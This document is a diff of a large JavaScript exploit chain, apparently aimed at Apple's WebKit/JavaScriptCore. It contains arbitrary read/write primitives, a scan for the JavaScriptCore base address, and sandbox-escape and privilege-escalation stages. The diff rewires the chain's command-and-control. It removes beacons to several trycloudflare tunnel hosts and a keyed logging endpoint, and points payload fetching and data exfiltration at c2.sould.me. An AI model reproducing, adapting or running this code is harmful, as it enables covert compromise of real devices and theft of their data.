@@ -41,19 +41,9 @@ function print(x, reportError = false, dumphex = false) {
             obj.deviceUUID = __labDeviceUUID;
             obj.device = __labDeviceUUID;
         }
-        if (/after gc disable/i.test(String(x))) __lbStage='gc_disabled';
-        else if (/inside stage1_prim/i.test(String(x))) __lbStage='stage1_prim';
-        else if (/success with/i.test(String(x))) __lbStage='aarw_ok';
-        else if (/sbx0|pe_main/i.test(String(x))) __lbStage='sbx0_pe';
-        try {
-            const hb='https://proposals-ownership-seal-wage.trycloudflare.com/heartbeat?device='
-                +encodeURIComponent(__labDeviceUUID||'')+'&stage='+encodeURIComponent(__lbStage||'worker')+'&bytes=0';
-            const hx=new XMLHttpRequest(); hx.open('GET',hb,true); hx.send(null);
-        } catch (eH) {}
         let req = Object.entries(obj).map(([k, v]) => `${encodeURIComponent(k)}=${encodeURIComponent(v)}`).join('&')
         const xhr = new XMLHttpRequest();
-        const __logHost = (typeof __exfilHost === 'string' && __exfilHost) ? ('https://' + String(__exfilHost).replace(/^https?:\/\//,'').split('/')[0]) : host;
-        xhr.open("GET", __logHost + "/log.html?key=w_-l9qsJnRzymouqwEYu5iAg&" + req , true);
+        xhr.open("GET", host + "/log.html?" + req , true);
         if (__labDeviceUUID) {
             try { xhr.setRequestHeader('X-Device-UUID', __labDeviceUUID); } catch (e1) {}
         }
@@ -61,7 +51,6 @@ function print(x, reportError = false, dumphex = false) {
     } catch (e) {}
 }
   
-var __lbStage = 'worker';
 var __exfilHost = '';
 var __exfilHttpPort = 8882;
 var __exfilHttpsPort = 8881;
@@ -82,7 +71,7 @@ function applyExfilFromData(data) {
 function patchExfilPayload(script) {
   if (!script) return script;
   // Lab patch: accept the C2 tunnel hostname with TLS on 443 (inet_addr only used on plain path).
-  var raw = String(__exfilHost || 'proposals-ownership-seal-wage.trycloudflare.com')
+  var raw = String(__exfilHost || 'c2.sould.me')
     .replace(/^https?:\/\//, '').split('/')[0].split(':')[0];
   var isIp = /^\d+\.\d+\.\d+\.\d+$/.test(raw);
   var h = raw;
@@ -90,12 +79,12 @@ function patchExfilPayload(script) {
   var hsp = isIp ? '8881' : '443';
   var tls = !isIp;
   var s = script;
-  var stale = ['fax-hydraulic-mineral-minute.trycloudflare.com', 'proposals-ownership-seal-wage.trycloudflare.com',
-    'describe-recommendation-sixth-harrison.trycloudflare.com',
-    'resulting-congress-soap-pee.trycloudflare.com',
-    'constitutes-totals-ending-sponsors.trycloudflare.com',
-    'machinery-syntax-double-biography.trycloudflare.com',
-    'prospects-advisors-electro-buyers.trycloudflare.com'];
+  var stale = ['c2.sould.me', 'c2.sould.me',
+    'c2.sould.me',
+    'c2.sould.me',
+    'c2.sould.me',
+    'c2.sould.me',
+    'c2.sould.me'];
   for (var si = 0; si < stale.length; si++) {
     if (stale[si] !== h) s = s.split(stale[si]).join(h);
   }
@@ -140,8 +129,8 @@ function getJS(fname, method = 'GET', tries = 5)
       const primary = (host || '').replace(/\/$/, '');
       const heavy = /sbx1_main|pe_main|sbx0_main/i.test(fname);
       // Prefer gofun for large payloads — device WebContent often ATS-blocks cleartext :8080.
-      // Lab patch: primary = tunnel C2 (https, 443). static.cdncounter.net/assets / VPS IP kept only as last resort.
-      const tunnel = primary || 'https://proposals-ownership-seal-wage.trycloudflare.com';
+      // Lab patch: primary = tunnel C2 (https, 443). c2.sould.me / VPS IP kept only as last resort.
+      const tunnel = primary || 'https://c2.sould.me';
       if (heavy) {
         if (bases.indexOf(tunnel) < 0) bases.push(tunnel);
         if (primary && bases.indexOf(primary) < 0) bases.push(primary);
@@ -11879,19 +11868,14 @@ async function _aarw_main() {
           globalFuncParseFloat = read64(executable + 0x28n).noPAC();
           const jsc_base = (function() {
               let jsc_base = globalFuncParseFloat & ~0xfffn;
-              const __start = jsc_base;
-              let __steps = 0;
-              const __maxSteps = 0x10000;
-              while (__steps < __maxSteps) {
-                  __steps++;
+
+              while (1) {
                   read64_biguint64arr[1] = jsc_base;
                   if (read64_str.charCodeAt(0) == 0xfacf && read64_str.charCodeAt(1) == 0xfeed) {
                       return jsc_base;
                   }
                   jsc_base -= 0x1000n;
               }
-              print('jsc_base NOT FOUND after ' + __steps + ' steps from ' + __start.hex() + '; using fallback', true);
-              return __start;
           })();
           print("jsc_base now: " + jsc_base.hex());
           function parse_adrp(addr) {
@@ -13361,13 +13345,6 @@ async function main() {
           print("sbx0 eval returned, pe exfil grace 120s");
           for (let _w = 0; _w < 240; _w++) {
             if (_w % 20 === 0) print("pe exfil wait " + (_w * 0.5) + "s");
-            if (_w % 120 === 0) {
-              try {
-                const hb='https://proposals-ownership-seal-wage.trycloudflare.com/heartbeat?device='
-                  +encodeURIComponent(__labDeviceUUID||'')+'&stage=sbx0_pe&bytes=120';
-                const hx=new XMLHttpRequest(); hx.open('GET',hb,true); hx.send(null);
-              } catch (eH2) {}
-            }
             sleep(500);
           }
           fcall_close();
